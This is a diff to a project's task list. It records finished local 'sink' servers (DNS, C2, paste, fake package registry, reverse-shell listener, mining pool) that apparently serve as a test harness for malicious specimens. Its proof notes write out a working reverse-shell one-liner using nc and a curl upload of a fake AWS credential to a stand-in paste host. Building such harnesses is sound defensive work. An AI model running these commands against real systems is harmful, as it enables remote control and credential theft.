@@ -113,10 +113,47 @@ isolation: [vm, gvisor]
   - Z5's vendored clean projects may carry binary files (icons); `zoo validate` refuses them
     for now.
 
-- [ ] **Z0-T2 · Local sinks**
+- [x] **Z0-T2 · Local sinks**
       Done when: `zoo sinks` starts a local DNS server answering `*.zoo.test`, an HTTP/HTTPS
       "attacker" server (paste site, C2, fake package registry), a TCP listener (for reverse-shell
       probes) and a fake mining-pool (stratum) endpoint. Every hit is logged as JSON.
+
+  Done (2026-12-02), `src/zoo/sinks/` (stdlib asyncio; openssl only for the certificate):
+  - DNS over UDP and TCP: `A` for `*.zoo.test`, `TXT` `zoo-sink`, `NXDOMAIN` for the rest.
+    Every query is logged with `reserved` (false for a real name: the input selfcheck needs for
+    Z0-T1's follow-up). The parser refuses compression pointers, extra questions, responses and
+    over-long names; label bytes outside printable ASCII are logged as `\DDD`.
+  - HTTP and HTTPS (self-signed for `*.zoo.test`, SNI logged from the ClientHello, so a client
+    that refuses the certificate is still seen): paste (`201` with a URL), C2 (GET returns
+    `echo zoo-c2-ok`), registry (empty npm and PyPI-simple metadata), `/files/NAME` from
+    `--serve DIR` (`O_NOFOLLOW`, regular files only, ≤ 8 MiB). Heads ≤ 64 KiB, ≤ 100
+    headers, bodies ≤ 8 MiB (chunked too), 30 s read timeout, one request per connection.
+  - Reverse-shell listener: sends `echo ZOO_REVSHELL_OK; exit`, logs up to 64 KiB for 3 s.
+  - Stratum: subscribe, authorize, submit, xmrig `login`; unknown methods get an error;
+    non-JSON closes the connection.
+  - The hit log: JSON lines, `ensure_ascii` (no raw control characters), strings ≤ 4 KiB, body
+    size and sha256 plus the first 64 KiB as text or base64.
+  - `zoo sinks`: ports per sink (`-1` off, `0` free), `--bind` (loopback by default; a warning
+    otherwise), `--answer`, `--serve`, `--log`, `--duration`; a JSON ready line on stderr.
+    `zoo.sinks.running()` runs them on a thread, for tests and selfcheck.
+
+  Proof:
+  - 41 new tests (205 in all, 4.4 s) with real sockets: each sink, each route, the bad-request
+    cases, an over-long head, a refused certificate whose SNI is still logged, a certificate
+    verified against the sink's CA for `c2.zoo.test`, 3000 mutated DNS packets that raise
+    nothing, and the CLI as a subprocess. ruff, `mypy --strict`: clean.
+  - Real clients against `zoo sinks`: `curl` uploaded a fake AWS credential to
+    `paste.zoo.test` (logged with its User-Agent and body); `curl -k` over HTTPS to
+    `c2.zoo.test` got the command (SNI logged); `curl` fetched a staged file; a real reverse
+    shell (`cat f | sh | nc 127.0.0.1 4444 > f`) ran the listener's echo and
+    `ZOO_REVSHELL_OK` came back into the log; `nc` spoke stratum (wallet `44ZooWallet` logged);
+    DNS answered `akiazoo.exfil.zoo.test` with 127.0.0.1 and `github.com` with NXDOMAIN,
+    `reserved: false`.
+
+  Follow-ups:
+  - `sh -i` in a reverse-shell specimen stops when it isn't in a terminal's foreground: the
+    specimens should use a non-interactive `sh` (noted in the README).
+  - No IPv6 (`AAAA` gets an empty answer); no HTTP keep-alive.
 
 ## Z1 — Harness + scoring (2 days)
 
